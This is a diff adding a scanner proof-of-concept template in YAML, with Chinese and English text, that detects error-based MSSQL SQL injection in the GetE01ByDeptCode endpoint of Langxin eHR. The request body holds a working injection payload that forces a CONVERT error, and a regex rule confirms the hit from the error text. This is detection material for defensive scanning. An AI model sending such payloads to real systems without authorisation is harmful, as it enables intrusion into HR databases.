@@ -1,0 +1,70 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0633
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /api/Com/GetE01ByDeptCode
+    Headers: 'Content-Type: application/json;charset=UTF-8'
+    PostData: '{"deptCode":"1'') AND 1=CONVERT(int,0x74737374657374313233) AND (''a''=''a"}'
+    AdditionalParams: ""
+    Remark: 探测请求：按判定依据发送注入/探测载荷
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: (?i)(Conversion failed|0x74737374657374313233)
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 朗新天霁智能eHR GetE01ByDeptCode SQL注入（MSSQL 报错）
+    Description: |-
+      朗新天霁的 /api/Com/GetE01ByDeptCode 接口存在SQL注入漏洞。
+      注入 CONVERT 溢出标记（None），MSSQL 报错回显 Conversion failed/十六进制标记即判定；只触发报错。
+      接口需鉴权或错误被吞掉时漏报。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置（注入类轮换数据库凭据、文件读取类排查敏感文件是否泄露、命令执行类排查失陷迹象）。
+    AffectedProducts: 朗新天霁
+  en:
+    Name: Langxin eHR SQL Injection (Error-based)
+    Description: |-
+      The /api/Com/GetE01ByDeptCode endpoint of Langxin eHR is affected.
+      Injects a CONVERT overflow marker (None); the MSSQL "Conversion failed" error or the hex marker confirms it. Error probing only.
+      Misses on authenticated endpoints or swallowed errors.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation to the endpoint; remediate by vulnerability type after a hit.
+    AffectedProducts: Langxin eHR
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
